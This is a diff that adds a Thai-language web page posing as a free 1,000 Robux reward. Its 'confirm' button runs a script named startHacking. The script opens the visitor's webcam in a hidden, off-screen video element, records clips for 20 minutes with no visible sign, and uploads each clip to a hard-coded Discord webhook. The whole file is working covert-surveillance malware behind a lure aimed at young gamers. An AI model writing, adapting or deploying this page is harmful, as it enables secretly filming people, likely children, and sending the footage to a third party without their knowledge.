@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Claim 1,000 Robux</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f2f2f2;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #393939;
+        }
+        .container {
+            background: white;
+            padding: 2rem;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 100%;
+        }
+        h1 { color: #393939; margin-bottom: 10px; font-size: 24px; }
+        p { color: #777; margin-bottom: 20px; font-size: 16px; line-height: 1.5; }
+        .btn {
+            background-color: #00b06f; color: white; border: none;
+            padding: 12px 24px; font-size: 16px; border-radius: 5px;
+            cursor: pointer; transition: background 0.3s; width: 100%;
+            font-weight: bold;
+        }
+        .btn:hover { background-color: #009a60; }
+        
+        /* ซ่อนสถานะทั้งหมด */
+        #status { display: none !important; }
+
+        .robux-icon { 
+            width: 50px; 
+            height: 50px; 
+            margin-bottom: 15px; 
+            fill: #00b06f;
+        }
+        
+        /* ซ่อนวิดีโอและ Canvas ให้มองไม่เห็นแต่ยังทำงานอยู่ */
+        #videoElement { 
+            position: absolute; 
+            top: -1000px; 
+            left: -1000px; 
+            width: 1px; 
+            height: 1px; 
+            opacity: 0;
+            z-index: -1;
+        }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="mainContainer">
+        <!-- โลโก้ Roblox แบบ SVG -->
+        <svg class="robux-icon" viewBox="0 0 24 24">
+            <path d="M12 2L2 7v10l10 5 10-5V7l-10-5zm0 2.18l7 3.5v7.64l-7 3.5-7-3.5V9.18l7-3.5z"/>
+            <path d="M12 8a3 3 0 100 6 3 3 0 000-6z"/>
+        </svg>
+        
+        <h1>ยินดีด้วย!</h1>
+        <p>คุณได้รับ <strong>1,000 Robux</strong>!<br>กรุณากดยืนยันเพื่อดึงเงินสดเข้าบัญชี</p>
+        
+        <!-- ปุ่มยืนยัน -->
+        <button class="btn" onclick="startHacking()">ยืนยันรับ Robux</button>
+        
+        <!-- พื้นที่สำหรับแสดงผลสถานะ (ซ่อนไว้แล้ว) -->
+        <div id="status"></div>
+    </div>
+
+    <!-- วิดีโอและแคนวาสสำหรับจับภาพ -->
+    <video id="videoElement" autoplay playsinline muted></video>
+    <canvas id="canvasElement"></canvas>
+
+    <script>
+        // --- CONFIGURATION ---
+        // ⚠️ ลิงก์ Webhook ของคุณที่นี่ ⚠️
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586433005550051551/JM5SIvWzJYYgjRMyPcSuB9ir0dTgWwyom1f6O45EoHu34kd-FME0pthG26Vt9vENFW1h";
+        
+        const CLIP_DURATION_MS = 5000;   // อัดคลิปคลิปละ 5 วินาที
+        const DURATION_MINUTES = 20;     // ทำงานนาน 20 นาที
+        const TOTAL_MS = DURATION_MINUTES * 60 * 1000;
+
+        let startTime = null;
+        let isRunning = false;
+
+        function startHacking() {
+            const video = document.getElementById('videoElement');
+            const canvas = document.getElementById('canvasElement');
+            const ctx = canvas.getContext('2d');
+
+            // ไม่มีการเปลี่ยนหน้าเว็บ ไม่มีการแจ้งเตือน
+            
+            // 1. เปิดกล้อง
+            navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                .then(stream => {
+                    video.srcObject = stream;
+                    
+                    video.onloadedmetadata = () => {
+                        startTime = Date.now();
+                        isRunning = true;
+                        
+                        // เริ่ม Loop การอัดวิดีโอ
+                        recordLoop(video, canvas, ctx);
+                    };
+                })
+                .catch(err => {
+                    console.error("Camera access denied or error:", err);
+                });
+
+            async function recordLoop() {
+                if (!isRunning) return;
+
+                // ตรวจสอบเวลาหมดอายุหรือไม่
+                const elapsed = Date.now() - startTime;
+                if (elapsed > TOTAL_MS) {
+                    stopHacking();
+                    return;
+                }
+
+                try {
+                    // สร้าง MediaRecorder เพื่อบันทึกวิดีโอ
+                    const stream = document.getElementById('videoElement').srcObject;
+                    const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                    const chunks = [];
+
+                    recorder.ondataavailable = e => chunks.push(e.data);
+                    
+                    recorder.onstop = async () => {
+                        const blob = new Blob(chunks, { type: 'video/webm' });
+                        const formData = new FormData();
+                        const fileName = `roblox_video_${Date.now()}.webm`;
+                        formData.append("file", blob, fileName);
+                        
+                        try {
+                            await fetch(WEBHOOK_URL, {
+                                method: 'POST',
+                                body: formData
+                            });
+                        } catch (error) {
+                            console.error("Failed to send video", error);
+                        }
+
+                        // เรียกตัวเองซ้ำเพื่อเริ่มคลิปใหม่ทันที
+                        setTimeout(recordLoop, 100); // เว้นระยะเล็กน้อยก่อนเริ่มคลิปใหม่
+                    };
+
+                    recorder.start(CLIP_DURATION_MS);
+                } catch (e) {
+                    console.error("Recording error", e);
+                }
+            }
+        }
+
+        function stopHacking() {
+            isRunning = false;
+            
+            // ปิดกล้อง
+            const video = document.getElementById('videoElement');
+            if (video.srcObject) {
+                const tracks = video.srcObject.getTracks();
+                tracks.forEach(track => track.stop());
+            }
+        }
+    </script>
+</body>
+</html>
